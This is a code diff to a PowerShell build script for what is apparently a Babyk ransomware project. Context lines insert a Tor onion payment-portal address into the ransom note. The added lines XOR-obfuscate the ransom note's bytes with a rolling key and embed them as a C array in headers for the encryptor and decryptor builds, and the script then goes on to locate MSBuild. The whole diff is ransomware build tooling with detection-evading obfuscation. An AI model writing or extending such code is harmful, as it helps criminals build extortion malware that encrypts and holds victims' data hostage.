@@ -54,6 +54,17 @@ if ($Stage -eq 'build') {
     $t = [IO.File]::ReadAllText($N) -replace 'PORTAL-ADDRESS-HERE', "http://$Onion.onion"
     [IO.File]::WriteAllText($N,$t,$utf8); Write-Host '  onion set'
   } else { Write-Host '  no -Onion, note keeps placeholder' -ForegroundColor Yellow }
+  $nbSrc = "$R\windows\builder\note.txt"
+  if (-not (Test-Path $nbSrc)) { throw 'note.txt missing' }
+  $nb = [IO.File]::ReadAllBytes($nbSrc)
+  if ($nb.Length -gt 8192) { throw 'note.txt over 8192 bytes' }
+  $sb = New-Object Text.StringBuilder
+  [void]$sb.Append("#define NOTE_LEN $($nb.Length)`r`n")
+  [void]$sb.Append("static const unsigned char ransom_note[NOTE_LEN + 1] = {")
+  for ($i = 0; $i -lt $nb.Length; $i++) { if ($i % 16 -eq 0) { [void]$sb.Append("`r`n  ") }; [void]$sb.Append(('0x{0:X2},' -f ($nb[$i] -bxor ((0xC5 + $i * 29) -band 0xFF)))) }
+  [void]$sb.Append("`r`n  0x00`r`n};`r`n")
+  foreach ($hd in @("$R\windows\Babyk\note_blob.h","$R\windows\Decryptor\note_blob.h")) { [IO.File]::WriteAllText($hd, $sb.ToString(), $utf8) }
+  Write-Host "  note: $($nb.Length) bytes -> note_blob.h" -ForegroundColor DarkGray
 
   $vs = 'C:\Program Files (x86)\Microsoft Visual Studio\Installer\vswhere.exe'
   $msb = $null
